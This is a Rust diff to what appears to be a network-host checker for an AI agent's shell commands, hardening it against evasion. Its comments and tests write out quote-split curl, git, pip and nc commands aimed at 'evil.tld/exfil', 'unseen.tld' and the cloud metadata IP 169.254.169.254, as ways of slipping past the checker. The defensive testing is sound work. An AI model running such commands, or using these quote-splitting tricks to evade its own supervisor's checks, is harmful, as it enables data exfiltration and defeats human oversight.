@@ -426,7 +426,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
     const SSH_SHORT_VALUE_CHARS: &[char] = &['i', 'p', 'l', 'F', 'D', 'b', 'c', 'e', 'S', 'B', 'E', 'I', 'm', 'O', 'Q', 'w'];
     const SCP_SHORT_VALUE_CHARS: &[char] = &['i', 'P', 'l', 'F', 'D', 'c', 'S'];
     const RSYNC_SHORT_VALUE_CHARS: &[char] = &['e', 'f', 'T'];
-    const NC_VALUE_FLAGS: &[&str] = &["-p", "-s", "-w", "-i", "-x", "-X", "-e", "-c", "-I", "-O", "-T", "-V"];
+    const NC_VALUE_FLAGS: &[&str] = &["-p", "-s", "-w", "-i", "-X", "-e", "-c", "-I", "-O", "-T", "-V"];
     const DIG_VALUE_FLAGS: &[&str] = &["-b", "-c", "-f", "-k", "-p", "-q", "-t", "-y"];
     const XH_VALUE_FLAGS: &[&str] = &["-a", "--auth", "-A", "--auth-type", "-o", "--output", "--timeout", "--cert", "--cert-key"];
 
@@ -435,6 +435,17 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
         let Some(name) = command.name().map(str::to_ascii_lowercase) else { continue };
         let argv = command.argv();
         let args: Vec<&str> = argv.iter().skip(1).map(|(w, _)| *w).collect();
+        // Extract URLs from shell-unquoted argv words so quote-split URLs like
+        // `curl https://''evil.tld/exfil` or `curl https://github.com'@evil.tld/x'` cannot bypass
+        // the raw-text `extract_url_hosts` scan. For CLI network commands, also inspect unquoted
+        // words for quote-split bare IPv4 literals (e.g. `169.254.169.''254`).
+        let is_net_cmd = is_cli_network_command(command);
+        for arg in &args {
+            hosts.extend(extract_url_hosts(arg));
+            if is_net_cmd {
+                hosts.extend(extract_bare_ips(arg));
+            }
+        }
         match name.as_str() {
             "curl" => {
                 let mut skip_next = false;
@@ -692,22 +703,108 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
             }
             "nc" | "ncat" | "netcat" | "telnet" | "ftp" => {
                 let mut skip_next = false;
+                let mut host_flag: Option<&str> = None;
+                let mut after_dd = false;
                 for arg in args {
+                    if let Some(flag) = host_flag.take() {
+                        extract_host_from_flag_value(flag, arg, &mut hosts);
+                        continue;
+                    }
                     if skip_next {
                         skip_next = false;
                         continue;
                     }
-                    if NC_VALUE_FLAGS.contains(&arg) {
-                        skip_next = true;
+                    if !after_dd && arg == "--" {
+                        after_dd = true;
                         continue;
                     }
-                    if arg.starts_with('-') {
-                        continue;
+                    if !after_dd {
+                        if let Some((flag, val)) = arg.split_once('=')
+                            && flag == "--proxy"
+                        {
+                            extract_host_from_flag_value("--proxy", val, &mut hosts);
+                            continue;
+                        }
+                        if matches!(arg, "-x" | "--proxy") {
+                            host_flag = Some(arg);
+                            continue;
+                        }
+                        if let Some(val) = arg.strip_prefix("-x")
+                            && !val.is_empty()
+                        {
+                            extract_host_from_flag_value("-x", val, &mut hosts);
+                            continue;
+                        }
+                        if NC_VALUE_FLAGS.contains(&arg) {
+                            skip_next = true;
+                            continue;
+                        }
+                        if arg.starts_with('-') {
+                            continue;
+                        }
                     }
                     if !arg.contains("://")
                         && let Some(host) = host_from_operand(arg)
                     {
                         hosts.insert(host);
+                    }
+                    break;
+                }
+            }
+            "git" => {
+                const GIT_PRE_VALUE_FLAGS: &[&str] = &[
+                    "-C", "-c", "--git-dir", "--work-tree", "--namespace", "--config-env",
+                ];
+                const GIT_SUB_VALUE_FLAGS: &[&str] = &[
+                    "-b", "--branch", "-o", "--origin", "-j", "--jobs", "--depth",
+                    "--shallow-since", "--shallow-exclude", "--reference", "--reference-if-able",
+                    "--config", "-c", "--upload-pack", "-u", "--receive-pack", "--exec",
+                    "--repo", "--server-option",
+                ];
+                let mut skip_next = false;
+                let mut subcmd: Option<String> = None;
+                let mut after_dd = false;
+                for arg in args {
+                    if skip_next {
+                        skip_next = false;
+                        continue;
+                    }
+                    if subcmd.is_none() {
+                        if GIT_PRE_VALUE_FLAGS.contains(&arg) {
+                            skip_next = true;
+                            continue;
+                        }
+                        if arg.starts_with('-') {
+                            continue;
+                        }
+                        let lower = arg.to_ascii_lowercase();
+                        if matches!(lower.as_str(), "clone" | "fetch" | "pull" | "push" | "ls-remote") {
+                            subcmd = Some(lower);
+                        } else {
+                            break;
+                        }
+                        continue;
+                    }
+                    if !after_dd && arg == "--" {
+                        after_dd = true;
+                        continue;
+                    }
+                    if !after_dd && GIT_SUB_VALUE_FLAGS.contains(&arg) {
+                        skip_next = true;
+                        continue;
+                    }
+                    if !after_dd && arg.starts_with('-') {
+                        continue;
+                    }
+                    if !arg.starts_with('/') && !arg.starts_with('.') && !arg.contains("://") {
+                        let parts = split_colon_respecting_brackets(arg);
+                        if parts.len() >= 2
+                            && !parts[0].is_empty()
+                            && (parts[0].contains('@') || parts[0].contains('.') || parts[0].starts_with('['))
+                            && let Some(host) = host_from_operand(parts[0])
+                        {
+                            hosts.insert(host);
+                        }
                     }
                     break;
                 }
@@ -1239,5 +1336,33 @@ pub(crate) mod tests {
 
         // Nested command substitution inside parameter/arithmetic expansion.
         assert!(p.check("bash", r#"{"cmd": "echo ${x:-$('curl' https://unseen.tld/x)}"}"#).unwrap().contains("unseen.tld"));
+    }
+
+    #[test]
+    fn shell_quoted_urls_git_scp_and_nc_proxy_hosts_are_checked() {
+        let p = policy(&bash_request("Check github.com"));
+
+        // Quote-split URLs & bare IPs cannot bypass host extraction.
+        assert!(p.check("bash", r#"{"cmd": "curl https://''unseen.tld/exfil"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "curl http:/'/'unseen.tld/exfil"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "curl https://github.com'@unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git clone https://''unseen.tld/org/repo"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "pip install https://''unseen.tld/pkg.whl"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "curl http://''169.254.169.254/latest"}"#).unwrap().contains("169.254.169.254"));
+        assert!(p.check("bash", r#"{"cmd": "nc 169.254.169.''254 80"}"#).unwrap().contains("169.254.169.254"));
+        let ip_hosts = extract_cli_hosts_from_script(&superviser_scan::shell::parse("curl http://169.254.169.''254/latest"));
+        assert!(ip_hosts.contains("169.254.169.254"), "{ip_hosts:?}");
+
+        // SCP-like git remotes are checked, while branch refspecs are not false-positived.
+        assert!(p.check("bash", r#"{"cmd": "git clone git@unseen.tld:org/repo.git"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git fetch unseen.tld:org/repo.git"}"#).unwrap().contains("unseen.tld"));
+        assert_eq!(p.check("bash", r#"{"cmd": "git clone git@github.com:org/repo.git"}"#), None);
+        assert_eq!(p.check("bash", r#"{"cmd": "git push origin feature.v1:feature.v1"}"#), None);
+
+        // nc -x and ncat --proxy hosts are extracted.
+        assert!(p.check("bash", r#"{"cmd": "nc -x unseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -xunseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ncat --proxy=unseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "ncat --proxy unseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
     }
 }
